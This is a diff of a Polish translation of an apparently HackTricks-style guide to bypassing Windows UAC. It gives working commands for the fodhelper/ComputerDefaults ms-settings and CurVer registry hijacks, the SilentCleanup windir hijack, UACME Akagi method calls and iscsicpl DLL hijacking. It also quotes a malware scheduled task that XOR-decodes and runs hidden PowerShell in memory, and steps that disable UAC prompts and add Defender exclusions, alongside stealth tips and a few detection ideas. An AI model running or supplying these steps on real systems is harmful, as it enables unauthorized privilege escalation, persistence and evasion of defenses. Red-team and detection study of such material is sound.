+### <span class="translation-source-anchor" id="elevated-com-interfaces-icmluautil--cmstplua"></span>Podniesione uprawnienia interfejsów COM (`ICMLuaUtil` / `CMSTPLUA`)
 
-Automatycznie podwyższane uprawnieniami obiekty COM pozostają praktycznym wektorem UAC w nowoczesnych kompilacjach systemu. UACME nadal śledzi `ICMLuaUtil` jako działający w obecnych gałęziach Windows, a narzędzia ofensywne wciąż dostosowują `CMSTPLUA`, łącząc interaktywny proces pulpitu, wykonanie 64-bitowe, a czasem podszywanie się pod PEB/proces przed wywołaniem COM Elevation Moniker.<sup>[[3]](#references)</sup>
+Obiekty COM z automatycznym podnoszeniem uprawnień nadal stanowią praktyczny wektor ataku na UAC w nowszych kompilacjach. UACME nadal oznacza `ICMLuaUtil` jako działający w aktualnych gałęziach systemu Windows, a narzędzia ofensywne wciąż dostosowują `CMSTPLUA`, łącząc interaktywny proces pulpitu, wykonanie 64-bitowe, a czasem podszywanie się pod PEB/proces przed wywołaniem monikera COM Elevation.<sup>[[3]](#references)</sup>
 
 Praktyczne wskazówki:
-- Preferuj proces **64-bitowy** w **interaktywnej sesji** użytkownika (zwykle `explorer.exe` lub jego proces potomny).
-- Jeśli surowy shell zawiedzie, ponów próbę z implementacji BOF / UACME zamiast korzystać z naiwnej otoczki `CreateProcess`.
-- Pamiętaj, że proces potomny zostanie uruchomiony w **oddzielnym procesie z podwyższonymi uprawnieniami**; wiele BOF-ów nie podwyższa uprawnień bieżącego beacona w miejscu.
+- Preferuj proces **64-bitowy** w **sesji interaktywnej** użytkownika (zwykle `explorer.exe` lub proces potomny).
+- Jeśli surowa powłoka zawiedzie, ponów próbę z poziomu implementacji BOF / UACME, zamiast używać naiwnej nakładki `CreateProcess`.
+- Zakładaj, że proces potomny zostanie uruchomiony jako **oddzielny proces z podwyższonymi uprawnieniami**; wiele BOF-ów nie podnosi uprawnień bieżącego beacona w miejscu.
 
 ### KRBUACBypass
 
-Dokumentacja i narzędzie dostępne pod adresem [https://github.com/wh0amitz/KRBUACBypass](https://github.com/wh0amitz/KRBUACBypass)
+Dokumentacja i narzędzie w [https://github.com/wh0amitz/KRBUACBypass](https://github.com/wh0amitz/KRBUACBypass)
 
-### Exploity omijania UAC
+### <span class="translation-source-anchor" id="uac-bypass-exploits"></span>Obejścia UAC
 
-[**UACME**](https://github.com/hfiref0x/UACME) to zbiór technik omijania UAC. Skompiluj go za pomocą Visual Studio lub MSBuild; kompilacja tworzy kilka plików wykonywalnych (na przykład `Source\Akagi\output\x64\Debug\Akagi.exe`), więc wybierz metodę odpowiednią dla kompilacji systemu docelowego.<sup>[[3]](#references)</sup>\
-Uważaj: niektóre metody omijania uruchamiają widoczne programy lub monity, które mogą zaalarmować użytkownika.<sup>[[3]](#references)</sup>
+[**UACME**](https://github.com/hfiref0x/UACME) to zbiór technik omijania UAC. Skompiluj go w Visual Studio lub za pomocą MSBuild; kompilacja tworzy kilka plików wykonywalnych (na przykład `Source\Akagi\output\x64\Debug\Akagi.exe`), więc wybierz metodę odpowiednią dla kompilacji systemu docelowego.<sup>[[3]](#references)</sup>\
+Uwaga: niektóre metody obejścia uruchamiają widoczne programy lub monity, które mogą zaalarmować użytkownika.<sup>[[3]](#references)</sup>
 
-UACME podaje **wersję kompilacji, od której dana technika zaczęła działać**.<sup>[[3]](#references)</sup> Możesz wyszukać technikę działającą na Twoich wersjach:
+UACME podaje **wersję kompilacji, od której każda technika zaczęła działać**.<sup>[[3]](#references)</sup> Możesz wyszukać technikę działającą w Twoich wersjach:
 
 ```powershell
 PS C:\> [environment]::OSVersion.Version
@@ -201,27 +201,27 @@ Major  Minor  Build  Revision
 10     0      14393  0
 ```
 
-Korzystając z [tej](https://en.wikipedia.org/wiki/Windows_10_version_history) strony, możesz ustalić wydanie Windows `1607` na podstawie numerów kompilacji.
+Na tej stronie [stronie](https://en.wikipedia.org/wiki/Windows_10_version_history) możesz też uzyskać wersję wydania systemu Windows `1607` na podstawie numeru kompilacji.
 
-Praktyczny workflow polega na tym, by najpierw **ocenić kompilację hosta**, a dopiero potem uruchomić pasującą metodę:
+Praktyczny sposób postępowania to najpierw **ustalić kompilację systemu**, a dopiero potem zastosować pasującą metodę:
 
 ```cmd
 python main.py --scan uac
 Akagi64.exe 33 C:\Windows\System32\cmd.exe
 ```
 
-- `WinPwnage` szybko porównuje lokalny build ze znanymi metodami UAC, co ułatwia szybkie odrzucenie nieaktualnych PoC.<sup>[[4]](#references)</sup>
-- `UACME` nadal jest najlepszym publicznym katalogiem do dopasowania bypassu do konkretnego builda. Wersja 3.7.1 dodała metody 83–85, a poprzednie wydanie ponownie przetestowało istniejące metody w **Windows 11 25H2**; ponownie sprawdź tabelę metod i informacje o wydaniach, zamiast zakładać, że stary PoC nadal działa bez zmian.<sup>[[3]](#references)[[9]](#references)</sup>
+- `WinPwnage` szybko porównuje lokalną kompilację ze znanymi metodami UAC, co przydaje się do szybkiego odrzucania nieaktualnych PoC.<sup>[[4]](#references)</sup>
+- `UACME` nadal pozostaje najlepszym publicznym katalogiem do dopasowywania metody obejścia do konkretnej kompilacji. W wersji 3.7.1 dodano metody 83–85, a w poprzednim wydaniu ponownie przetestowano istniejące metody w systemie **Windows 11 25H2**; sprawdź ponownie tabelę metod i informacje o wydaniu, zamiast zakładać, że stary PoC nadal działa bez zmian.<sup>[[3]](#references)[[9]](#references)</sup>
 
-### Łańcuchy WNF/UIAccess obsługujące Always Notify (UACME 3.7.1)
+### <span class="translation-source-anchor" id="always-notify-capable-wnfuiaccess-chains-uacme-371"></span>Łańcuchy WNF/UIAccess działające przy ustawieniu Always Notify (UACME 3.7.1)
 
-`Always Notify` nie eliminuje wszystkich bypassów UAC. UACME 3.7.1 implementuje trzy nowe metody x64, które łączą kontrolowany przez użytkownika stan środowiska/protokołu z zachowaniem podwyższonych uprawnień zaplanowanego zadania lub UIAccess, i oznacza je wszystkie jako `AlwaysNotify compatible`:<sup>[[3]](#references)[[9]](#references)</sup>
+Ustawienie `Always Notify` nie eliminuje wszystkich metod omijania UAC. UACME 3.7.1 implementuje trzy nowe metody x64 łączące kontrolowany przez użytkownika stan środowiska/protokołu z działaniem podwyższonego zadania zaplanowanego lub UIAccess, i oznacza je wszystkie jako `AlwaysNotify compatible`:<sup>[[3]](#references)[[9]](#references)</sup>
 
-- **83 — UnifiedConsent:** przekieruj `SystemRoot`, aby zadanie wyzwalane przez WNF `\Microsoft\Windows\ConsentUX\UnifiedConsent\UnifiedConsentSyncTask` spowodowało, że podwyższony proces `taskhostw.exe` załaduje bocznie `unifiedconsent.dll`. UACME śledzi tę metodę od Windows 10 build 19041.
-- **84 — TabTip:** użyj tego samego prymitywu zmiennej środowiskowej wobec UIAccess `TabTip.exe`, który ładuje `windows.storage.dll`, `ApplicationTargetedFeatureDatabase.dll` lub `rsaenh.dll` — zależnie od builda — a następnie wykonaj pivot z uzyskanego kontekstu UIAccess o wysokiej integralności. UACME śledzi tę metodę od Windows 8.1 / Server 2016.
-- **85 — Narrator:** przejmij protokół `feedback-hub` dla danego użytkownika, steruj Narratorem za pomocą `Alt+CapsLock+F`, a następnie uruchom zapisywalną kopię `osk.exe`, która załaduje bocznie `OskSupport.dll`. Wymaga to interaktywnego pulpitu; metoda jest śledzona od Windows 10 1809 / Server 2019.
+- **83 — UnifiedConsent:** przekieruj `SystemRoot`, aby wyzwalany przez WNF `\Microsoft\Windows\ConsentUX\UnifiedConsent\UnifiedConsentSyncTask` spowodował, że uruchomiony z podwyższonymi uprawnieniami `taskhostw.exe` załaduje bocznie `unifiedconsent.dll`. UACME śledzi tę metodę od kompilacji 19041 systemu Windows 10.
+- **84 — TabTip:** zastosuj ten sam mechanizm zmiennej środowiskowej wobec UIAccess `TabTip.exe`, który w zależności od kompilacji ładuje `windows.storage.dll`, `ApplicationTargetedFeatureDatabase.dll` lub `rsaenh.dll`, a następnie przejdź do działania z kontekstu UIAccess o wysokim poziomie integralności. UACME śledzi tę metodę od Windows 8.1 / Server 2016.
+- **85 — Narrator:** przejmij protokół `feedback-hub` przypisany do użytkownika, steruj Narratorem za pomocą `Alt+CapsLock+F`, a następnie uruchom zapisywalną kopię `osk.exe`, która załaduje bocznie `OskSupport.dll`. Wymaga to interaktywnego pulpitu; UACME śledzi tę metodę od Windows 10 1809 / Server 2019.
 
-Po zbudowaniu jednostek payloadu i Akagi zgodnie z dokumentacją UACME wywołaj pasujący numer metody (opcjonalne polecenie domyślnie ma wartość `cmd.exe`):
+Po zbudowaniu jednostek ładunku i Akagi zgodnie z dokumentacją UACME wywołaj odpowiednią metodę, podając jej numer (opcjonalne polecenie domyślnie ma wartość `cmd.exe`):
 
 ```cmd
 Akagi64.exe 83 C:\Windows\System32\cmd.exe
@@ -229,11 +229,11 @@ Akagi64.exe 84 C:\Windows\System32\cmd.exe
 Akagi64.exe 85 C:\Windows\System32\cmd.exe
 ```
 
-Metody 84 i 85 zależą od UIAccess/interakcji z pulpitem, więc nie należy oczekiwać, że będą działać bez zmian w Session 0 lub nieinteraktywnej powłoce usługi. Wszystkie trzy metody modyfikują stan środowiska/protokołu i umieszczają pliki DLL; po testach sprawdź implementację i usuń te artefakty.<sup>[[3]](#references)[[9]](#references)</sup>
+Metody 84 i 85 zależą od UIAccess i interakcji z pulpitem, więc nie oczekuj, że będą działać bez zmian w sesji 0 lub w nieinteraktywnej powłoce usługi. Wszystkie trzy manipulują stanem środowiska/protokołu i umieszczają pliki DLL; sprawdź implementację i usuń te artefakty po testach.<sup>[[3]](#references)[[9]](#references)</sup>
 
-### UAC Bypass – fodhelper.exe (Registry hijack)
+### <span class="translation-source-anchor" id="uac-bypass--fodhelperexe-registry-hijack"></span>Obejście UAC – fodhelper.exe (przejęcie klucza rejestru)
 
-Zaufany plik binarny `fodhelper.exe` jest automatycznie podnoszony do wyższych uprawnień w nowoczesnym systemie Windows. Po uruchomieniu odczytuje poniższą ścieżkę rejestru bieżącego użytkownika, nie sprawdzając czasownika `DelegateExecute`. Umieszczenie tam polecenia pozwala procesowi o poziomie Medium Integrity (użytkownik należy do grupy Administrators) uruchomić proces o poziomie High Integrity bez monitu UAC.
+Zaufany plik binarny `fodhelper.exe` jest automatycznie uruchamiany z podwyższonymi uprawnieniami w nowoczesnych wersjach systemu Windows. Po uruchomieniu odczytuje poniższą ścieżkę rejestru dla bieżącego użytkownika, nie weryfikując czasownika `DelegateExecute`. Umieszczenie tam polecenia pozwala procesowi o średnim poziomie integralności (użytkownik należy do grupy Administratorzy) uruchomić proces o wysokim poziomie integralności bez monitu UAC.
 
 Ścieżka rejestru odczytywana przez fodhelper:
 ```text
@@ -241,7 +241,7 @@ HKCU\Software\Classes\ms-settings\Shell\Open\command
 ```
 
 <details>
-<summary>Kroki PowerShell (ustaw payload, a następnie uruchom)</summary>
+<summary>Kroki w PowerShellu (ustaw ładunek, a następnie wyzwól)</summary>
 
 ```powershell
 # Optional: from a 32-bit shell on 64-bit Windows, spawn a 64-bit PowerShell for stability
@@ -263,18 +263,18 @@ Remove-Item -Path "HKCU:\Software\Classes\ms-settings\Shell\Open" -Recurse -Forc
 ```
 
 </details>
-Uwagi:
-- Działa, gdy bieżący użytkownik należy do grupy Administrators, a poziom UAC jest domyślny/łagodny (nie „Always Notify” z dodatkowymi ograniczeniami).
-- Użyj ścieżki `sysnative`, aby uruchomić 64-bitowy PowerShell z 32-bitowego procesu w 64-bitowym systemie Windows.
-- Payload może być dowolnym poleceniem (PowerShell, cmd lub ścieżka do pliku EXE). Aby zachować dyskrecję, unikaj interfejsów użytkownika wyświetlających monity.
+Notes:
+- Działa, gdy bieżący użytkownik należy do grupy Administratorzy, a poziom UAC jest domyślny/łagodny (nie ustawiono opcji „Zawsze powiadamiaj” z dodatkowymi ograniczeniami).
+- Użyj ścieżki `sysnative`, aby uruchomić 64-bitowy PowerShell z procesu 32-bitowego w 64-bitowym systemie Windows.
+- Ładunkiem może być dowolne polecenie (PowerShell, cmd lub ścieżka do pliku EXE). Dla zachowania dyskrecji unikaj interfejsów wyświetlających monity.
 
-#### Wyzwalanie `ComputerDefaults.exe` dla tego samego handlera `ms-settings`
+#### <span class="translation-source-anchor" id="computerdefaultsexe-trigger-for-the-same-ms-settings-handler"></span>Wyzwalanie `ComputerDefaults.exe` dla tego samego programu obsługi `ms-settings`
 
-`ComputerDefaults.exe` rozwiązuje to samo skojarzenie `ms-settings\Shell\Open\command` dla bieżącego użytkownika co `fodhelper.exe`.<sup>[[13]](#references)[[14]](#references)</sup> Po ustawieniu domyślnego polecenia i pustej wartości `DelegateExecute` powyżej użyj `Start-Process "$env:WINDIR\System32\ComputerDefaults.exe"` jako alternatywnego wyzwalacza; nie powtarzaj konfiguracji rejestru.<sup>[[13]](#references)[[14]](#references)</sup> Wymagania dotyczące administratora o średnim poziomie integralności i zasad UAC opisane w uwagach dotyczących `fodhelper.exe` powyżej nadal obowiązują.<sup>[[2]](#references)[[3]](#references)</sup> UACME wymienia ten wyzwalacz począwszy od Windows 10 RS4 (build 17134), więc zweryfikuj go na docelowym buildzie.<sup>[[3]](#references)</sup>
+`ComputerDefaults.exe` używa tego samego skojarzenia `ms-settings\Shell\Open\command` dla bieżącego użytkownika co `fodhelper.exe`.<sup>[[13]](#references)[[14]](#references)</sup> Po ustawieniu powyżej domyślnego polecenia i pustej wartości `DelegateExecute` użyj `Start-Process "$env:WINDIR\System32\ComputerDefaults.exe"` jako alternatywnego wyzwalacza; nie powtarzaj konfiguracji rejestru.<sup>[[13]](#references)[[14]](#references)</sup> Nadal obowiązują warunki wstępne dotyczące administratora o średnim poziomie integralności i zasad UAC opisane powyżej w uwagach dotyczących `fodhelper.exe`.<sup>[[2]](#references)[[3]](#references)</sup> UACME kataloguje ten wyzwalacz od wersji Windows 10 RS4 (kompilacja 17134), dlatego sprawdź go na docelowej kompilacji.<sup>[[3]](#references)</sup>
 
-#### Wariant hijack CurVer/rozszerzenia (tylko HKCU)
+#### <span class="translation-source-anchor" id="curverextension-hijack-variant-hkcu-only"></span>Wariant przejęcia CurVer/rozszerzenia (tylko HKCU)
 
-Nowsze próbki nadużywające `fodhelper.exe` pomijają `DelegateExecute` i zamiast tego **przekierowują ProgID `ms-settings`** za pomocą wartości `CurVer` dla bieżącego użytkownika. Automatycznie podnoszony plik binarny nadal rozwiązuje handler w `HKCU`, więc do umieszczenia kluczy nie jest potrzebny token administratora:<sup>[[5]](#references)</sup>
+Najnowsze próbki nadużywające `fodhelper.exe` omijają `DelegateExecute` i zamiast tego **przekierowują identyfikator ProgID `ms-settings`** za pomocą wartości `CurVer` dla bieżącego użytkownika. Plik binarny uruchamiany automatycznie z podwyższonymi uprawnieniami nadal wyszukuje program obsługi w `HKCU`, więc do umieszczenia kluczy nie są potrzebne uprawnienia administratora:<sup>[[5]](#references)</sup>
 
 ```powershell
 # Point ms-settings to a custom extension (.thm) and map that extension to our payload
@@ -285,17 +285,17 @@ Set-ItemProperty -Path "HKCU:\Software\Classes\ms-settings" -Name "CurVer" -Valu
 Start-Process "C:\\Windows\\System32\\fodhelper.exe"   # auto-elevates and runs rKXujm.exe
 ```
 
-Po uzyskaniu podwyższonych uprawnień malware często **wyłącza przyszłe monity**, ustawiając `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` na `0`, a następnie stosuje dodatkowe techniki unikania wykrycia (np. `Add-MpPreference -ExclusionPath C:\ProgramData`) i odtwarza mechanizm persistence, aby uruchamiać się z wysokim poziomem integralności. Typowe zadanie persistence zapisuje na dysku **skrypt PowerShell zaszyfrowany XOR-em** i co godzinę dekoduje go oraz wykonuje w pamięci:<sup>[[5]](#references)</sup>
+Po uzyskaniu podwyższonych uprawnień złośliwe oprogramowanie często **wyłącza przyszłe monity** , ustawiając `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` na `0`, a następnie stosuje dodatkowe techniki unikania obrony (np. `Add-MpPreference -ExclusionPath C:\ProgramData`) i odtwarza mechanizmy utrwalania, aby działać z wysokim poziomem integralności. Typowe zadanie utrwalające zapisuje na dysku **zaszyfrowany operacją XOR skrypt PowerShell** , a następnie co godzinę dekoduje go i wykonuje w pamięci:<sup>[[5]](#references)</sup>
 
 ```powershell
 schtasks /create /sc hourly /tn "OneDrive Startup Task" /rl highest /tr "cmd /c powershell -w hidden $d=[IO.File]::ReadAllBytes('C:\ProgramData\VljE\zVJs.ps1');$k=[Text.Encoding]::UTF8.GetBytes('Q');for($i=0;$i -lt $d.Length;$i++){$d[$i]=$d[$i]-bxor$k[$i%$k.Length]};iex ([Text.Encoding]::UTF8.GetString($d))"
 ```
 
-Ta odmiana nadal usuwa dropper i pozostawia tylko staged payloads, przez co wykrywanie wymaga monitorowania **hijacku `CurVer`**, manipulacji `ConsentPromptBehaviorAdmin`, tworzenia wykluczeń Defendera lub zadań harmonogramu, które deszyfrują PowerShell w pamięci.<sup>[[5]](#references)</sup>
+Ten wariant nadal usuwa plik-droppera i pozostawia tylko przygotowane ładunki, przez co wykrywanie opiera się na monitorowaniu **przejęcia `CurVer`**, manipulacji wartością `ConsentPromptBehaviorAdmin`, tworzenia wykluczeń w Defenderze lub zadań harmonogramu, które odszyfrowują PowerShell w pamięci.<sup>[[5]](#references)</sup>
 
-### Obejście UAC przez zadanie `SilentCleanup` (`HKCU\Environment\windir`)
+### <span class="translation-source-anchor" id="uac-bypass-via-silentcleanup-task-hkcuenvironmentwindir"></span>Obejście UAC za pomocą zadania `SilentCleanup` (`HKCU\Environment\windir`)
 
-`SilentCleanup` uruchamia `cleanmgr.exe` z najwyższymi uprawnieniami i rozwija `%windir%` ze środowiska użytkownika. Jeśli kontrolujesz `HKCU\Environment\windir`, możesz przekierować to rozwinięcie do dowolnego polecenia i uzyskać wysoki poziom integralności bez okna dialogowego zgody.<sup>[[8]](#references)</sup> Tę metodę nadal warto testować na najnowszych kompilacjach, ponieważ UACME wciąż obsługuje tę technikę, a śledzenie najnowszych zgłoszeń wskazuje, że w Windows 11 24H2 mogą wystarczyć niewielkie zmiany w cudzysłowach.<sup>[[3]](#references)</sup>
+`SilentCleanup` uruchamia `cleanmgr.exe` z najwyższymi uprawnieniami i rozwija zmienną `%windir%` ze środowiska użytkownika. Jeśli kontrolujesz `HKCU\Environment\windir`, możesz przekierować to rozwinięcie do dowolnego polecenia i uzyskać wysoki poziom integralności bez okna dialogowego z monitem o zgodę.<sup>[[8]](#references)</sup> Tę metodę warto nadal testować w nowszych kompilacjach, ponieważ UACME wciąż uwzględnia tę technikę, a najnowsze zgłoszenia wskazują, że w systemie Windows 11 24H2 mogą być potrzebne jedynie niewielkie korekty cudzysłowów.<sup>[[3]](#references)</sup>
 
 ```cmd
 reg add "HKCU\Environment" /v windir /d "cmd.exe /c start powershell.exe" /f
@@ -303,51 +303,51 @@ schtasks /Run /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup"
 reg delete "HKCU\Environment" /v windir /f
 ```
 
-Jeśli zadanie cytuje ścieżkę w tej kompilacji, ponów próbę z payloadem kończącym się cudzysłowem (na przykład `cmd.exe"`). Po testach zawsze usuń `HKCU\Environment\windir`.
+Jeśli w danej kompilacji zadanie ujmuje ścieżkę w cudzysłowy, ponów próbę, dodając cudzysłów na końcu ładunku (na przykład `cmd.exe"`). Po testach zawsze usuń `HKCU\Environment\windir`.
 
-#### Więcej UAC bypass
+#### <span class="translation-source-anchor" id="more-uac-bypass"></span>Więcej metod obejścia UAC
 
-Wiele klasycznych metod UAC bypass, które wykorzystują przepływy interfejsu użytkownika, obiekty COM lub interakcję z pulpitem, wymaga **pełnej interaktywnej sesji** z ofiarą; zwykły shell `nc.exe` lub usługa działająca w **Session 0** często nie wystarczą.
+Wiele klasycznych metod obejścia UAC, które wykorzystują przepływy interfejsu użytkownika, obiekty COM lub interakcję z pulpitem, wymaga **pełnej sesji interaktywnej** ofiary; zwykła powłoka `nc.exe` lub usługa działająca w **sesji 0** często nie wystarczą.
 
-Często można to rozwiązać za pomocą sesji **meterpreter**. Przenieś się do **process**, którego wartość **Session** wynosi **1**:
+Często można to rozwiązać za pomocą sesji **meterpreter** . Przenieś się do **procesu** , którego wartość **Session** wynosi **1**:
 
-![Ustaw ms-settings na niestandardowe rozszerzenie (.thm) i przypisz to rozszerzenie do naszego payloadu — Więcej UAC bypass: Można to zrobić za pomocą sesji meterpreter. Przenieś się do procesu, którego wartość Session...](<../../images/image (863).png>)
+![Wskaż ms-settings na niestandardowe rozszerzenie (.thm) i przypisz to rozszerzenie do naszego payloadu — więcej metod obejścia UAC: Możesz to zrobić za pomocą sesji meterpreter. Przenieś się do procesu, którego wartość Session...](<../../images/image (863).png>)
 
 (_explorer.exe_ powinien działać)
 
-### UAC Bypass z GUI
+### <span class="translation-source-anchor" id="uac-bypass-with-gui"></span>Obejście UAC z użyciem GUI
 
-Jeśli masz dostęp do **GUI, możesz po prostu zaakceptować monit UAC**, gdy się pojawi; nie potrzebujesz wtedy technicznego obejścia. Dlatego uzyskanie sesji GUI często wystarcza, by ominąć praktyczne utrudnienia wprowadzane przez UAC.
+Jeśli masz dostęp do **GUI, możesz po prostu zaakceptować monit UAC** , gdy się pojawi; w rzeczywistości nie potrzebujesz technicznego obejścia. Dlatego uzyskanie sesji GUI często wystarcza, by ominąć utrudnienia powodowane przez UAC.
 
-Co więcej, jeśli uzyskasz sesję GUI, z której ktoś korzystał (potencjalnie przez RDP), mogą być w niej uruchomione **narzędzia z uprawnieniami administratora**, za pomocą których można na przykład bezpośrednio **uruchomić** **cmd** **jako administrator**, bez ponownego wyświetlania monitu UAC, jak [**https://github.com/oski02/UAC-GUI-Bypass-appverif**](https://github.com/oski02/UAC-GUI-Bypass-appverif). Może to być nieco bardziej **stealthy**.
+Co więcej, jeśli uzyskasz sesję GUI, z której ktoś korzystał (potencjalnie przez RDP), znajdziesz tam **narzędzia działające jako administrator** , z których możesz na przykład **uruchomić** **cmd** bezpośrednio **jako administrator** bez ponownego wyświetlenia monitu UAC, na przykład za pomocą [**https://github.com/oski02/UAC-GUI-Bypass-appverif**](https://github.com/oski02/UAC-GUI-Bypass-appverif). Może to być nieco bardziej **dyskretne**.
 
-### Głośny brute-force UAC bypass
+### <span class="translation-source-anchor" id="noisy-brute-force-uac-bypass"></span>Głośne, siłowe obejście UAC
 
-Jeśli hałas jest akceptowalny, narzędzie takie jak [**ForceAdmin**](https://github.com/Chainski/ForceAdmin) może wielokrotnie żądać podniesienia uprawnień, aż użytkownik zaakceptuje monit.
+Jeśli hałas nie stanowi problemu, narzędzie takie jak [**ForceAdmin**](https://github.com/Chainski/ForceAdmin) może wielokrotnie żądać podwyższenia uprawnień, aż użytkownik je zaakceptuje.
 
-### Własne obejście — podstawowa metodyka UAC bypass
+### <span class="translation-source-anchor" id="your-own-bypass---basic-uac-bypass-methodology"></span>Własna metoda obejścia — podstawowa metodologia obchodzenia UAC
 
-Jeśli przyjrzysz się **UACME**, zauważysz, że **wiele metod UAC bypass wykorzystuje DLL hijacking** (często polegający na tym, że podwyższony proces ładuje kontrolowaną przez atakującego bibliotekę DLL z zapisywalnej ścieżki). [Przeczytaj, jak znaleźć podatność DLL hijacking](../windows-local-privilege-escalation/dll-hijacking/index.html).
+Jeśli przyjrzysz się **UACME** , zauważysz, że **wiele metod obejścia UAC wykorzystuje podmianę biblioteki DLL** (często polegającą na tym, że uruchomiony z podwyższonymi uprawnieniami plik binarny ładuje kontrolowaną przez atakującego bibliotekę DLL z zapisywalnej lokalizacji). [Przeczytaj ten tekst, aby dowiedzieć się, jak znaleźć lukę umożliwiającą podmianę biblioteki DLL](../windows-local-privilege-escalation/dll-hijacking/index.html).
 
-1. Znajdź plik binarny, który wykonuje **autoelevate** (sprawdź, czy po uruchomieniu działa na wysokim poziomie integralności).
-2. Za pomocą procmon znajdź zdarzenia "**NAME NOT FOUND**", które mogą wskazywać na podatność **DLL Hijacking**.
-3. Prawdopodobnie trzeba będzie **zapisać** bibliotekę DLL w jednej z **chronionych ścieżek** (na przykład C:\Windows\System32), do których nie masz uprawnień zapisu. Możesz to obejść, używając:
-   1. **wusa.exe**: Windows 7,8 i 8.1. Umożliwia wyodrębnienie zawartości pliku CAB do chronionych ścieżek (ponieważ to narzędzie działa na wysokim poziomie integralności).
+1. Znajdź plik binarny, który **automatycznie uzyskuje podwyższone uprawnienia** (sprawdź, czy po uruchomieniu działa na wysokim poziomie integralności).
+2. Za pomocą procmon znajdź zdarzenia „**NAME NOT FOUND**”, które mogą wskazywać na podatność na **podmianę biblioteki DLL**.
+3. Prawdopodobnie trzeba będzie **zapisać** bibliotekę DLL w jednej z **chronionych lokalizacji** (takiej jak C:\Windows\System32), do których nie masz uprawnień do zapisu. Możesz to obejść, używając:
+   1. **wusa.exe**: Windows 7, 8 i 8.1. Umożliwia wypakowanie zawartości pliku CAB do chronionych lokalizacji (ponieważ to narzędzie działa na wysokim poziomie integralności).
    2. **IFileOperation**: Windows 10.
-4. Przygotuj **skrypt**, który skopiuje bibliotekę DLL do chronionej ścieżki, a następnie uruchomi podatny plik binarny wykonujący autoelevate.
+4. Przygotuj **skrypt** , który skopiuje bibliotekę DLL do chronionej lokalizacji, a następnie uruchomi podatny plik binarny automatycznie uzyskujący podwyższone uprawnienia.
 
-### Inna technika UAC bypass
+### <span class="translation-source-anchor" id="another-uac-bypass-technique"></span>Inna technika obejścia UAC
 
-Polega na sprawdzeniu, czy **plik binarny z autoElevated** próbuje **odczytać** z **rejestru** **nazwę/ścieżkę** pliku **binarnego** lub **polecenia**, które ma zostać **uruchomione** (jest to ciekawsze, jeśli plik binarny szuka tych informacji w **HKCU**).
+Polega na sprawdzeniu, czy **plik binarny automatycznie uzyskujący podwyższone uprawnienia** próbuje **odczytać** z **rejestru** **nazwę/ścieżkę** **pliku binarnego** lub **polecenia** , które ma zostać **wykonane** (jest to szczególnie interesujące, jeśli plik binarny szuka tych informacji w **HKCU**).
 
-### UAC bypass przez `SysWOW64\iscsicpl.exe` + DLL hijacking z użyciem ścieżki użytkownika `PATH`
+### <span class="translation-source-anchor" id="uac-bypass-via-syswow64iscsicplexe--user-path-dll-hijack"></span>Obejście UAC przez podmianę biblioteki DLL z `SysWOW64\iscsicpl.exe` + użytkownika `PATH`
 
-32-bitowy plik `C:\Windows\SysWOW64\iscsicpl.exe` to plik binarny z **auto-elevated**, którego można nadużyć, by załadować `iscsiexe.dll` zgodnie z kolejnością wyszukiwania. Jeśli umieścisz złośliwy plik `iscsiexe.dll` w folderze **zapisywalnym przez użytkownika**, a następnie zmodyfikujesz `PATH` bieżącego użytkownika (na przykład przez `HKCU\Environment\Path`), tak aby ten folder był przeszukiwany, Windows może załadować bibliotekę DLL atakującego do podwyższonego procesu `iscsicpl.exe` **bez wyświetlania monitu UAC**.<sup>[[1]](#references)[[6]](#references)</sup>
+32-bitowy plik `C:\Windows\SysWOW64\iscsicpl.exe` jest plikiem binarnym **automatycznie uzyskującym podwyższone uprawnienia** , którego można nadużyć do załadowania `iscsiexe.dll` zgodnie z kolejnością wyszukiwania. Jeśli możesz umieścić złośliwy plik `iscsiexe.dll` w folderze **zapisywalnym przez użytkownika** , a następnie zmodyfikować zmienną `PATH` bieżącego użytkownika (na przykład przez `HKCU\Environment\Path`), tak aby system przeszukiwał ten folder, Windows może załadować bibliotekę DLL atakującego do procesu `iscsicpl.exe` działającego z podwyższonymi uprawnieniami **bez wyświetlania monitu UAC**.<sup>[[1]](#references)[[6]](#references)</sup>
 
-Uwagi praktyczne:
-- Jest to przydatne, gdy bieżący użytkownik należy do grupy **Administrators**, ale z powodu UAC działa na poziomie **Medium Integrity**.
-- W tym obejściu istotna jest kopia z folderu **SysWOW64**. Traktuj kopię z **System32** jako osobny plik binarny i niezależnie sprawdź jej działanie.
-- Ta technika łączy **auto-elevation** i **DLL search-order hijacking**, dlatego ten sam workflow ProcMon, którego używa się przy innych metodach UAC bypass, przyda się do sprawdzenia, czy brakująca biblioteka DLL jest ładowana.
+Praktyczne uwagi:
+- Jest to przydatne, gdy bieżący użytkownik należy do grupy **Administratorzy** , ale z powodu UAC działa z poziomem **średniej integralności** .
+- Kopia **SysWOW64** jest właściwa dla tego obejścia. Traktuj kopię **System32** jako osobny plik binarny i niezależnie zweryfikuj jego działanie.
+- Mechanizm łączy **automatyczne podwyższanie uprawnień** z **przejęciem kolejności wyszukiwania bibliotek DLL**, dlatego ten sam sposób pracy z ProcMon, który sprawdza się przy innych obejściach UAC, jest przydatny do zweryfikowania braku ładowanej biblioteki DLL.
 
 Minimalny przebieg:
 
@@ -358,38 +358,38 @@ C:\Windows\System32\cmd.exe /c C:\Windows\SysWOW64\iscsicpl.exe
 ```
 
 Pomysły na wykrywanie:
-- Generuj alerty o `reg add` / zapisach w rejestrze do `HKCU\Environment\Path`, po których natychmiast następuje uruchomienie `C:\Windows\SysWOW64\iscsicpl.exe`.
-- Szukaj `iscsiexe.dll` w **kontrolowanych przez użytkownika** lokalizacjach, takich jak `%TEMP%` lub `%LOCALAPPDATA%\Microsoft\WindowsApps`.
-- Koreluj uruchomienia `iscsicpl.exe` z nieoczekiwanymi procesami potomnymi lub ładowaniem bibliotek DLL spoza standardowych katalogów Windows.
+- Generuj alerty dotyczące polecenia `reg add` / zapisów w rejestrze do `HKCU\Environment\Path`, po których bezpośrednio następuje uruchomienie `C:\Windows\SysWOW64\iscsicpl.exe`.
+- Szukaj pliku `iscsiexe.dll` w lokalizacjach **kontrolowanych przez użytkownika** , takich jak `%TEMP%` lub `%LOCALAPPDATA%\Microsoft\WindowsApps`.
+- Koreluj uruchomienia `iscsicpl.exe` z nieoczekiwanymi procesami potomnymi lub ładowaniem bibliotek DLL spoza standardowych katalogów systemu Windows.
 
